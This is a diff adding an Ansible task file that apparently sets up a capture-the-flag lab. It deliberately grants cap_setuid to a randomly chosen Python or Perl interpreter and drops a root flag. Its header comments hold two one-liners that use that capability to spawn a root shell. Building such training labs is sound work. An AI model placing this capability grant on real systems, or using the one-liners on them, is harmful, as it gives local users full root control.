@@ -1,0 +1,39 @@
+---
+# Privesc: cap_setuid on an interpreter
+#   python3 -c 'import os; os.setuid(0); os.execl("/bin/sh", "sh")'
+#   perl -e 'use POSIX; POSIX::setuid(0); exec "/bin/sh"'
+- name: Install setcap and the candidate interpreters
+  ansible.builtin.apt:
+    name: [libcap2-bin, python3, perl]
+    update_cache: true
+
+- name: Pick the interpreter
+  ansible.builtin.set_fact:
+    cap_binary: "{{ cap_binaries | random(seed=flag) }}"
+
+# setcap refuses symlinks (/usr/bin/python3 -> python3.12): resolve the real file
+- name: Resolve the interpreter's real path
+  ansible.builtin.stat:
+    path: "/usr/bin/{{ cap_binary }}"
+  register: cap_link
+
+- name: Remember it
+  ansible.builtin.set_fact:
+    cap_path: "{{ cap_link.stat.lnk_source | default(cap_link.stat.path) }}"
+
+- name: Read its current capabilities
+  ansible.builtin.command: getcap {{ cap_path }}
+  register: cap_current
+  changed_when: false
+
+- name: Give it cap_setuid
+  ansible.builtin.command: setcap cap_setuid+ep {{ cap_path }}
+  when: "'cap_setuid' not in cap_current.stdout"
+
+- name: Drop the root flag
+  ansible.builtin.copy:
+    content: "{{ flag }}\n"
+    dest: /root/root.txt
+    owner: root
+    group: root
+    mode: "0400"
